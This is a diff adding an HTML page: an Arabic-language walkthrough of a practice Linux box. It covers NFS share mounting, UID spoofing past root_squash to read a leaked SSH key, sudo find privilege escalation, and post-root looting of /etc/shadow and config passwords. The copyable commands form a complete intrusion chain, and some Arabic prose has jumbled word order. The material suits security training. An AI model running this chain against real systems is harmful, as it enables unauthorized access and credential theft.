@@ -1,0 +1,142 @@
+<article class="lab-panel" id="labs-lab04" hidden>
+<h2 class="lab-panel-title" data-i18n="labs.lab04_title" data-i18n-html="1">lab04</h2>
+<div class="lab-body">
+<p>· 04 لابتفاعلي DEVBOX (Linux + NFS + root_squash)</p>
+<p>10.10.11.58 ( على Ubuntu 22.04 ) مشينلينكس</p>
+<p>معتنبيهاتنقاطالتحسين، root حتى sudo find ثم، k.saeed كـ SSH إلى root_squash و NFS من</p>
+<h2>( Attack Chain ) ملخصالمسار</h2>
+<p>Samba و NFS مشينلينكسفيها Nmap (22, 80, 111, 139, 445, 2049, 3306, 8080) 1</p>
+<p>وظهرتالملفات،ربطبدونيوزرأوباسورد showmount -e + mount /srv/share</p>
+<p><code>2</code></p>
+<p>dev_notes.txt + id_rsa</p>
+<p>وانرفضتقراءة، 600 وصلاحيته UID 1001 الملفملك root_squash: Permission denied</p>
+<p><code>3</code></p>
+<p>Kali على root</p>
+<p>id_rsa فيقرأ، بنفسرقمالمالك Kali يوزرمحليعلى Local user UID 1001 4</p>
+<p>دخولبالمفتاحالخاص SSH k.saeed@10.10.11.58 -i id_rsa 5</p>
+<p>GTFOBins من find استغلال sudo -l: (ALL) NOPASSWD: /usr/bin/find 6</p>
+<p>root شل root + proof.txt 7</p>
+<p>وتلميح، وباسوردقاعدةالبيانات، deploy يوزر Loot: /etc/shadow, history, ss, 10.10.11.90</p>
+<p><code>8</code></p>
+<p><code>pivot</code></p>
+<h2>.1 قراءةالبورتاتوأولخطوةبدونبياناتدخول</h2>
+<p>نتيجة nmap على 10.10.11.58</p>
+<div class="tablewrap"><table><thead><tr>
+<th>PORT</th>
+<th>STATE</th>
+<th>SERVICE</th>
+</tr></thead><tbody>
+<tr><td>22/tcp</td><td>open</td><td>ssh</td></tr>
+<tr><td>80/tcp</td><td>open</td><td>http</td></tr>
+<tr><td>111/tcp</td><td>open</td><td>rpcbind</td></tr>
+<tr><td>139/tcp</td><td>open</td><td>netbios-ssn</td></tr>
+<tr><td>445/tcp</td><td>open</td><td>microsoft-ds</td></tr>
+<tr><td>2049/tcp</td><td>open</td><td>nfs</td></tr>
+<tr><td>3306/tcp</td><td>open</td><td>mysql</td></tr>
+<tr><td>8080/tcp</td><td>open</td><td>http-proxy</td></tr>
+</tbody></table></div>
+<p>البورت 22 يعني ، SSH وهوشائعفيلينكس . البورتات 111 / 2049 تعني rpcbind و ، NFS وهذامؤشرقويعلىلينكس . البورتات 139 / 445 هنا Samba علىلينكس،موويندوز . ونعرفهذامنمخرجات nxc لاحقًا: ). Unix (Samba 4.15.13 البورت 3306 يعني ، MySQL ونجّربعليهدخولافتراضيمرةوحدةبس . البورتات 80 / 8080 تعنيموقعينويب . مافيه 88 ولا ، 389 يعنيالمشينمو . DC</p>
+<p>تقييمقراركالأول التقييم وشفكرتفيه #</p>
+<p>صح تجربةالدخولالافتراضيعلى SMB و ، NFS وفحصالويبوجمع 1 اليوزرات صح ماعندكيوزر،فماتستخدم hydra إلالوجّربتالدخولالافتراضي 2 على MySQL</p>
+<p>صح ماعندك IP لـ ، DC فماتقدرتستخدمأدواتالدومين 3</p>
+<p>صح تجّرب MySQL بدونماتتجاهل ، NFS والأهمتجمعمعلوماتقبل 4</p>
+<p>النتيجة . 4/4 :بدأتبالتعدادبدونبياناتدخول،وماتجاهلت . NFS</p>
+<p>( SMB + MySQL + Web + NFS ) التعدادالمبدئي .2 والويب MySQL و SMB فحص</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code>nxc smb 10.10.11.58 -u &#x27;&#x27; -p &#x27;&#x27; --shares</code></pre></div>
+<pre class="lab-output"><code>SMB 10.10.11.58 445 DEVBOX [*] Unix (Samba 4.15.13)</code></pre>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code># Share: IPC$ only</code></pre></div>
+<p>mysql -h 10.10.11.58 -u root</p>
+<pre class="lab-output"><code>ERROR 1130 (HY000): Host &#x27;10.10.14.8&#x27; is not allowed to connect
+to this MySQL server</code></pre>
+<p>. ومافيهشيرقابلللقراءة، IPC$ ماعطتإلا null جلسة: SMB . فالمشكلةموفيالباسورد،جهازكأصلًا IP السيرفريرفضالاتصالمن: MySQL . الافتراضية Apache2 صفحة: 80 البورت . فقط Dev Portal v1.2 صفحةتسجيلدخول: 8080 البورت</p>
+<p>2049 علىالبورت NFS فحص : الأوامروالمخرجات</p>
+<p>showmount -e 10.10.11.58</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code>Export list for 10.10.11.58:</code></pre></div>
+<p>/srv/share *</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code>sudo mkdir -p /mnt/nfs
+sudo mount -t nfs 10.10.11.58:/srv/share /mnt/nfs
+ls -la /mnt/nfs</code></pre></div>
+<p>-rw-r--r-- 1 1001 1001 132 Dec 21 dev_notes.txt -rw------- 1 1001 1001 2602 Dec 21 id_rsa</p>
+<p>: dev_notes.txt محتوى</p>
+<p>Moving old SSH key out of /home/k.saeed/.ssh to /srv/share temporarily. Web app on 8080 runs as k.saeed (dev build).</p>
+<p>: Kali على root وأنت id_rsa حاولتتقرأ</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code>sudo cat /mnt/nfs/id_rsa</code></pre></div>
+<p>cat: /mnt/nfs/id_rsa: Permission denied</p>
+<p>. انرفض Kali على root ومعذلك . يعنيالمالكبسيقرأه 600 وصلاحيته، UID 1001 الملفملك</p>
+<p>root .3 كيفيشتغل NFS وليشانرفض سألتقبلالإجابة &quot; :كيفدخلت nfs هنا؟وهليحتاجيوزرأودخلتبالديفلت &quot; . هذاشرحمختصرفيأربعنقاط: بدونيوزرأوباسورد NFS :مافيهتسجيلدخولمثل SMB أو . FTP /srv/share السماحبالـ : IP السيرفريحددمينيربطالمجلدمنملف . /etc/exports علامة * جنب تعنيإنأي IP مسموحله . الثقةبرقم : UID بعدالربط،السيرفريعتمدعلىرقمالـ UID اللييرسلهجهازك ،موعلىاسماليوزر . أي UID غير 0 يصّدقهالسيرفركماهو . : root_squash الإعدادالافتراضييحّول ( UID 0 ) root إلى ، nobody عشانماياخذصلاحية root على ملفاتالسيرفر . عشانكذا sudo cat انرفض .</p>
+<p><code>Kali</code></p>
+<p>خطواتالربطمن showmount -e 10.10.11.58</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code>sudo mkdir -p /mnt/nfs
+sudo mount -t nfs 10.10.11.58:/srv/share /mnt/nfs
+ls -la /mnt/nfs</code></pre></div>
+<p>بعدالربطتتعاملمع /mnt/nfs كأنهمجلدعاديعلىجهازك ،لكنالصلاحياتيحددهاالسيرفرحسبالـ . UID</p>
+<p>تقييمقراركالثاني قلتبصراحة &quot; :مدريسيناريو nfs جديدعلي ،علمنيالاجابهالصحمعالتعليل&quot; . فمااخترتخيار،وطلبتالشرح .</p>
+<p>التقييم الخيار #</p>
+<p>الصح تسوييوزرمحليعلى Kali بنفس ، UID 1001 وتقرأالمفتاح، 1 وتدخل SSH كـ k.saeed</p>
+<p>غلط root على Kali chmod أورفع SUID وأنت 2</p>
+<p>غلط hydra على SSH 3</p>
+<p>غلط secretsdump / nxc --sam 4</p>
+<p>تنبيهمهم (نقطةتحسين ) 1</p>
+<p>وشصار :سيناريو NFS كانجديدعليك ،فماعرفتإنالحلهومطابقةالـ ، UID وإن root على Kali ما يقدريغّيرصلاحياتالملفعلىالسيرفر . ، ( UID 0 ) root فـ root_squash التصحيح :الملف id_rsa ملك UID 1001 وصلاحيته . 600 وأنت حّولكإلى . nobody الحلإنكتسوييوزرمحليعلى Kali رقمه ، 1001 وتقرأالملفبهذااليوزر .</p>
+<p>ليشالخيار 2 غلط chmod :وأنت root يواجهنفسالمشكلة ،لأن root_squash يمنعكتغّيرصلاحيات ملفاتالسيرفر . ليشالخيار 3 غلط :عندكمفتاحخاصشبهجاهز ،فكسرالباسوردضوضاءوبطيءبدونداعي . ليشالخيار 4 غلط secretsdump / --sam :أدواتويندوز ) ، ( SAM / NTLM والمشينلينكس،وماعندك بياناتدخولأصلًا .</p>
+<p>تنبيهمهم (نقطةتحسين ) 2</p>
+<p>التوقفوسطاللابعشانتفهم : NFS هذاممتازللتعّلم،وسؤالكعنطريقةالدخولوّضحلكالفكرةمنأساسها . 600 و root قاعدةالاختبار :لاتوقفطويل . نّفذبالترتيب showmount -e :ثم ، mount وإذالقيتملف انرفض ،طابقالـ UID مباشرة .</p>
+<p>والدخول UID 1001 قراءةالمفتاحبـ :الأوامر</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code>sudo useradd -u 1001 -m nfsreader
+sudo -u nfsreader cp /mnt/nfs/id_rsa /home/nfsreader/id_rsa
+sudo chown nfsreader:nfsreader /home/nfsreader/id_rsa
+sudo chmod 600 /home/nfsreader/id_rsa
+sudo -u nfsreader ssh -i /home/nfsreader/id_rsa k.saeed@10.10.11.58</code></pre></div>
+<p>لونسختبـ . sudo -u nfsreader cp بـ nfsreader انسخالمفتاحوأنتاليوزر: ملاحظةدقيقة . لنفسالسبب Permission denied ويرجعلك، مرةثانية root فأنت sudo cp</p>
+<p>: المخرجات</p>
+<p>Welcome to Ubuntu 22.04.3 LTS (DEVBOX) k.saeed@devbox:~$ id</p>
+<pre class="lab-output"><code>uid=1001(k.saeed) gid=1001(k.saeed) groups=1001(k.saeed)</code></pre>
+<p>k.saeed@devbox:~$ sudo -l User k.saeed may run the following commands on devbox: (ALL) NOPASSWD: /usr/bin/find</p>
+<p>. بدونباسورد /usr/bin/find يسمحلكتشّغل sudo و، k.saeed صارعندكشلكـ</p>
+<p>root رفعالصلاحياتإلى .4</p>
+<p>تقييمقراركالثالث التقييم وشفكرتفيه #</p>
+<p>صح GTFOBins من find استغلال 1</p>
+<p>صح ماتنفع Potato فعائلة،المشينلينكس 2</p>
+<p>صح فيويندوز ntds.dit لأن،مايحتاج 3</p>
+<p>صح استغلالالنواةآخرحللأنهممكنيخربالمشين 4</p>
+<p>. اخترتالمسارالنظيفمباشرة . 4/4 : النتيجة</p>
+<p>استغلال sudo find</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code>sudo /usr/bin/find . -exec /bin/bash \; -quit</code></pre></div>
+<p><code>whoami</code></p>
+<p><code>root</code></p>
+<p><code>id</code></p>
+<p>)uid=0(root) gid=0(root) groups=0(root</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code>cat /root/proof.txt</code></pre></div>
+<pre class="lab-output"><code>9f2c4a81b7e6d053c8a1f0e4d3b2c1a0</code></pre>
+<p>find مع -exec يشّغل ، /bin/bash ولأن sudo يشّغلهكـ root يطلعلكشل . root -quit يوقف find بعدأولملف ،فمايكررالشل .</p>
+<h2>.5 جمعالمعلوماتبعد ( Loot ) root</h2>
+<p>تقييمالسؤالالإضافي التقييم وشفكرتفيه #</p>
+<p>صح 1000 قراءة ، /etc/shadow و /etc/passwd لليوزراتفوق 1 وهلعندهم ، shell والبورتاتالداخلية ،والـ history</p>
+<p>صح أداةويندوز ،ماتنفعهنا 2</p>
+<p>صح أداةويندوز ،ماتنفعهنا 3</p>
+<p>صح أداةويندوز ،ماتنفعهنا 4</p>
+<p>النتيجة . 4/4 :رفضت diskshadow / mimikatz / Potato / Golden Ticket لأنهاأدواتويندوز .</p>
+<p>علىلينكس root ترتيبسريعبعد . 640 حتىلوصلاحيته root تقرأهكـ: /etc/shadow . bash / sh والليعندهم 1000 اليوزراتفوق: /etc/passwd . وملفاتالإعدادبحثًاعنباسوردات history الـ . /root/.ssh و /home/*/.ssh في SSH مفاتيح . /etc/hosts و ss -tulpn و ip a : الشبكةالداخلية : المخرجاتالمحاكاة</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code># /etc/passwd</code></pre></div>
+<p>k.saeed:x:1001:1001::/home/k.saeed:/bin/bash deploy:x:1002:1002::/home/deploy:/bin/bash</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code># /etc/shadow</code></pre></div>
+<p>root:$6$rounds=5000$rT9x...:20000:0:99999:7::: k.saeed:$6$rounds=5000$kS2m...:20000:0:99999:7::: deploy:$6$rounds=5000$dP7q...:20000:0:99999:7:::</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code>grep -Rni &#x27;pass\|mysql\|ssh&#x27; /home /var/www /opt 2&gt;/dev/null</code></pre></div>
+<p>/opt/devportal/config.yml: db_user: portal /opt/devportal/config.yml: db_pass: Portal#58 /home/deploy/.bash_history: ssh root@10.10.11.90</p>
+<p>ss -tulpn 127.0.0.1:3306 mysqld 0.0.0.0:22 sshd 0.0.0.0:8080 java (dev portal)</p>
+<p>. /bin/bash ( وعنده UID 1002 ) deploy : يوزرثاني . يعنيمحلي،بس 127.0.0.1:3306 يسمععلى MySQL و، Portal#58 :باسوردقاعدةالبياناتمنالإعداد . علىمشينثانية pivot وهذاتلميحلـ، ssh root@10.10.11.90 فيه history الـ . إلافيلابلاحق pivot ومانكملالـ، ( DEVBOX ) 4 هناينتهيلاب</p>
+<p>(مرجعسريعقبلالاختبار) ملخصنقاطالانتباهوالتحسين التصحيح / القاعدةالذهبية الموقف / وشفكرتفيه</p>
+<p>root_squash يحّول UID 0 إلى . nobody لوملف 600 و سيناريو NFS جديد،وماعرفتليش root انرفض root انرفض ،سّويوزربنفس UID المالك</p>
+<p>نفسالمشكلة root :مضغوطإلى ، nobody فمايغّيرصلاحياتملفات root على Kali تغييرالصلاحياتبـ chmod وأنت السيرفر</p>
+<p>انسخبـ sudo -u nfsreader cp عشانتكون UID 1001 وقت نسخالمفتاحبـ sudo cp</p>
+<p>القراءة المفتاحالخاصأسرعوأهدأمنكسرالباسورد hydra على SSH معوجودمفتاح</p>
+<p>شوفمخرجات Unix (Samba) : nxc يعنيلينكس . والبورتات 445 مفتوح،فهلالمشينويندوز؟ 22 + 111 + 2049 مؤشراتلينكس</p>
+<p>ممتازللتعّلم . فيالاختبار showmount :ثم mount ثممطابقةالـ التوقفلفهمالنظريةوسطاللاب</p>
+<p><code>UID</code></p>
+<p>/etc/shadow و /etc/passwd لليوزراتفوق ، 1000 والـ بعد root علىلينكس ، history والبورتاتالداخلية ،ومفاتيح SSH</p>
+<p>نقاطقوةممتازةظهرتعندك</p>
+<p>القرارالأول : 4/4 بدأتبـ SMB و NFS والويببدونبياناتدخول . أّجلت hydra لأنماعندكيوزرات ،واعتبرتفحص MySQL الافتراضيتجربةسريعةمرةوحدة . عرفتإنالمشينمو ، DC فمااستخدمتأدواتالدومين . ماتجاهلت NFS عشان ، MySQL وقلتإنالأهمجمعالمعلوماتقبل . سألت &quot;كيفدخلت nfs ؟&quot; قبلماتجاوب ،وهذافهمللأساسقبلالحفظ . قلتبصراحةإنالسيناريوجديد،وطلبتالتعليلوليشالخياراتالثانيةغلط .</p>
+<p>رفعالصلاحيات : 4/4 اخترت GTFOBins لـ ، find واستبعدت Potato و ، ntds.dit وخّليت استغلالالنواةآخرحل . جمعالمعلومات : 4/4 ذكرت /etc/shadow واليوزراتفوق 1000 والـ shell والبورتاتالداخليةوالـ ، history ورفضتأدواتويندوز .</p>
+</div>
+<p class="lab-pdf-dl"><a href="labs/lab04-devbox-walkthrough-darkmode.pdf" download>Download original PDF</a></p>
+</article>
